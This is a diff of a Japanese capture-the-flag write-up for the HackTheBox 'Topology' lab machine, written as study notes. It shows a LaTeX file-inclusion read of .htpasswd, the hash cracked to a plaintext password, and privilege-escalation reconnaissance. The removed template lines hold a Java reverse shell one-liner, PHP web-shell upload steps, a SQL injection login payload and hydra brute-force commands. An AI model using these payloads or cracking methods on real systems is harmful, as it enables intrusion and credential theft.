@@ -1,25 +1,4 @@
 # Machine - topology
-
-　Step0：
-
-　　ターゲットドメインの確定->paper.htb
-
-　Step1：
-
-　　サブドメインの列挙 -> office.paper, chat.office.paper
-　　
-　Step2：
-
-　　エンドポイントの抽出
-
-　Step3：
-
-　　パラメータの抽出
-
-　Step4：
-
-　　スキャンの開始
-　　
 ## port scan
 
 SSHとHTTPが開いている。
@@ -86,13 +65,11 @@ PORT      STATE         SERVICE
 http://latex.topology.htb/equation.php
 サブドメインにlatexが付いているので、/etc/hostsに追加する。
 
-
 ## Enumulation
-
 
 ### サブドメイン探索
 
-サブドメインがありそうなので、調べてみる。
+サブドメインが他にもありそうなので、調べてみる。
 
 dev.topology.htb, stats.topology.htb を見つけた。
 
@@ -126,7 +103,7 @@ wget http://stats.topology.htb/files/../etc/passwd
 
 ### ファイル探索
 
-いくつか見つかったが、アクセス権限がなかったり、目ぼしいものは見つからず。
+パスワードは、.htpasswdにあるが、403でアクセス権限がなかった。
 
 ```text
 ┌──(kali㉿kali)-[~/htb/topology]
@@ -166,7 +143,7 @@ $\lstinputlisting{/var/www/dev/.htpasswd}$
 vdaisley:$apr1$1ONUB/S2$58eeNVirnRDB5zAIbIxTY0
 ```
 
-上記パスワードハッシュはAPR1-MD5とのこと。
+上記パスワードハッシュはAPR1-MD5とのこと。(Chat GPTに聞いてみた)
 ```
 The string is typically in the format: `$apr1$salt$hashed_password`
 
@@ -175,124 +152,45 @@ The string is typically in the format: `$apr1$salt$hashed_password`
 - `hashed_password`: The result of hashing the password and salt.
 ```
 
-john the ripperでハッシュフォーマットを調べてみると、"md5crypt"とのこと。
+john the ripperで解析すると、calculus20 とのこと。
+
 ```
 ┌──(kali㉿kali)-[~/htb/topology]
 └─$ cat id.txt   
 vdaisley:$apr1$1ONUB/S2$58eeNVirnRDB5zAIbIxTY0
 
 ┌──(kali㉿kali)-[~/htb/topology]
-└─$ john --show=formats id.txt  
-[{"lineNo":1,"login":"vdaisley","ciphertext":"$apr1$1ONUB/S2$58eeNVirnRDB5zAIbIxTY0","rowFormats":[{"label":"md5crypt","prepareEqCiphertext":true,"canonHash":["$apr1$1ONUB/S2$58eeNVirnRDB5zAIbIxTY0"]},{"label":"md5crypt-long","prepareEqCiphertext":true,"canonHash":["$apr1$1ONUB/S2$58eeNVirnRDB5zAIbIxTY0"]}]}]
-
-┌──(kali㉿kali)-[~/htb/topology]
-└─$ john id.txt --wordlist=~/SecLists/Passwords/Leaked-Databases/rockyou-75.txt  --format=md5crypt  
+└─$ john id.txt -w=/usr/share/wordlists/rockyou.txt                                                         
+Warning: detected hash type "md5crypt", but the string is also recognized as "md5crypt-long"
+Use the "--format=md5crypt-long" option to force loading these as that type instead
 Using default input encoding: UTF-8
 Loaded 1 password hash (md5crypt, crypt(3) $1$ (and variants) [MD5 256/256 AVX2 8x3])
 Press 'q' or Ctrl-C to abort, almost any other key for status
-0g 0:00:00:00 DONE (2023-08-14 04:35) 0g/s 86994p/s 86994c/s 86994C/s 19591959..171183
+calculus20       (vdaisley)     
+1g 0:00:00:11 DONE (2023-08-14 05:32) 0.08920g/s 88810p/s 88810c/s 88810C/s caleb1012..calcula95
+Use the "--show" option to display all of the cracked passwords reliably
 Session completed. 
 ```
 
-vdaisley　19591959　とのこと。
+vdaisley / calculus20でログインできた。
 
+ユーザーフラグゲット。
 
+PATHのsnapってなんだろ？
+```
+┌──(kali㉿kali)-[~/htb/topology]
+└─$ ssh topology.htb -l vdaisley
 
+-bash-5.0$ cat user.txt
 
-
-
-
-### #impacket というpythonライブラリでWindowsにアクセスすることもできることもある。
-
-```text
-┌──(kali㉿kali)-[~/tool/impacket]
-└─$ psexec.py administrator:@10.129.59.146
-                                                       
+-bash-5.0$ id
+uid=1007(vdaisley) gid=1007(vdaisley) groups=1007(vdaisley)
+-bash-5.0$ env
+...
+PATH=/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin:/usr/games:/usr/local/games:/snap/bin
+...
 ```
 
-### ブラウザにログインして、ログイン画面でSQL Injectionしてみる。
-```text
-username: admin '#
-password: tekitou
-```
-
-### ブラウザにログインして、それっぽいID/PWで試し見る
-#hydra で事前に用意したID/Passのそれぞれの組み合わせでログインできないかBruteForceで試す。
-
-```
-┌──(kali㉿kali)-[~/htb/markup]
-└─$ hydra -L ids.txt -P pass.txt 10.129.95.225 http-post-form "/:username=^USER^&password=^PASS^:Wrong Credentials"
-Hydra v9.1 (c) 2020 by van Hauser/THC & David Maciejak - Please do not use in military or secret service organizations, or for illegal purposes (this is non-binding, these *** ignore laws and ethics anyway).
-
-Hydra (https://github.com/vanhauser-thc/thc-hydra) starting at 2021-11-22 09:05:29
-[DATA] max 16 tasks per 1 server, overall 16 tasks, 50 login tries (l:5/p:10), ~4 tries per task
-[DATA] attacking http-post-form://10.129.95.225:80/:username=^USER^&password=^PASS^:Wrong Credentials
-[80][http-post-form] host: 10.129.95.225   login: admin   password: password
-1 of 1 target successfully completed, 1 valid password found
-Hydra (https://github.com/vanhauser-thc/thc-hydra) finished at 2021-11-22 09:05:35
-
-```
-
-```text
-admin:admin
-guest:guest
-user:user
-root:root
-administrator:password
-```
-
-[The top 10 most common passwords list 2021](https://cybernews.com/best-password-managers/most-common-passwords/) を試し見る。
-```text
-123456
-123456789
-qwerty
-password
-12345
-qwerty123
-1q2w3e
-12345678
-111111
-1234567890
-```
-
-### ソフトバージョンをもとに、github等で脆弱性まとめがないか
-
-### mfsconsole関連で攻撃方法がないか調べてみる。
-
-## Foothold
-### Reverse shellを試してみる。
-ローカルマシン側で #netcat でリッスンさせる。
-```text
-//ローカルマシン
-$ nc -lnvp 8000
-```
-[Reverse Shell Cheat Sheet](https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Methodology%20and%20Resources/Reverse%20Shell%20Cheatsheet.md)  に色々な言語のReverse Shellがあるので、これをサーバ側で実行させる。
-
-
-```text
-String host="10.0.0.1";
-int port=8000;
-String cmd="/bin/bash";
-Process p=new ProcessBuilder(cmd).redirectErrorStream(true).start();Socket s=new Socket(host,port);InputStream pi=p.getInputStream(),pe=p.getErrorStream(), si=s.getInputStream();OutputStream po=p.getOutputStream(),so=s.getOutputStream();while(!s.isClosed()){while(pi.available()>0)so.write(pi.read());while(pe.available()>0)so.write(pe.read());while(si.available()>0)po.write(si.read());so.flush();po.flush();Thread.sleep(50);try {p.exitValue();break;}catch (Exception e){}};p.destroy();s.close();
-```
-
-
-### phpのリバースシェル
-#PHP の #Reverseshell は
-```/usr/share/webshells/php/php-reverse-shell.php```にあるファイルを使う。
-
-上記ファイルのIP/portを自身のIPと適当なポートにして
-アップロードする。
-
-Attacker側でncを使ってリッスンしておいて、下記URLにアクセスして、
-リバースシェルを取ることができる。
-```http://10.129.41.80/uploads/php-reverse-shell.php```
-
-### 使いやすいシェル
-
-```
-python3 -c'import pty;pty.spawn("/bin/bash")'
-```
 
 ## 管理者権限を取得
 
@@ -300,23 +198,29 @@ python3 -c'import pty;pty.spawn("/bin/bash")'
 
 権限昇格のための情報を収集する #LinPEAS [github](https://github.com/carlospolop/PEASS-ng/tree/master/linPEAS) を実行する。
 
-strapiサーバにはDNSがないので、kaliローカルに置いたファイルをwgetしてもっていく。
+```
+╔══════════╣ CVEs Check                   
+Vulnerable to CVE-2021-3560 
+
+╔══════════╣ Active Ports                 
+╚ https://book.hacktricks.xyz/linux-hardening/privilege-escalation#open-ports                                                 
+tcp        0      0 127.0.0.53:53           0.0.0.0:*               LISTEN      -     //DNS                                     
+tcp        0      0 0.0.0.0:22              0.0.0.0:*               LISTEN      -                                             
+tcp6       0      0 :::80                   :::*                    LISTEN      -                                             
+tcp6       0      0 :::22                   :::*                    LISTEN      -                                                                                  
+-rwsr-xr-x 1 root root 1.2M Apr 18  2022 /usr/bin/bash 
 
 ```
-kali $ wget https://github.com/carlospolop/PEASS-ng/releases/download/refs%2Fpull%2F260%2Fmerge/linpeas.sh
 
-kali $ python3 -m http.server 8000
-
-strapi@horizontall:/tmp$ wget http://10.10.14.3:8000/linpeas.sh
-strapi@horizontall:/tmp$ chmod +x linpeas.sh
-strapi@horizontall:/tmp$ ./linpeas.sh
+CVE-2021-3560-Polkit-Privilege-Esclation が
 
 ```
-
-```
-# Output to file
-./linpeas.sh -a > /dev/shm/linpeas.txt #Victim
-less -r /dev/shm/linpeas.txt #Read with colors
+-bash-5.0$ ps aux|grep pol
+root          83  0.0  0.0      0     0 ?        I<   Aug13   0:00 [edac-poller]
+root         211  0.0  0.0      0     0 ?        I<   Aug13   0:00 [mpt_poll_0]
+avahi        700  0.0  0.0   8528  3640 ?        Ss   Aug13   0:00 avahi-daemon: running [topology.local]
+root         721  0.0  0.2 234572  8868 ?        Ssl  Aug13   0:00 /usr/lib/policykit-1/polkitd --no-debug
+vdaisley   63666  0.0  0.0   8900   720 pts/1    S+   06:08   0:00 grep pol
 ```
 
 ### WinPEAS
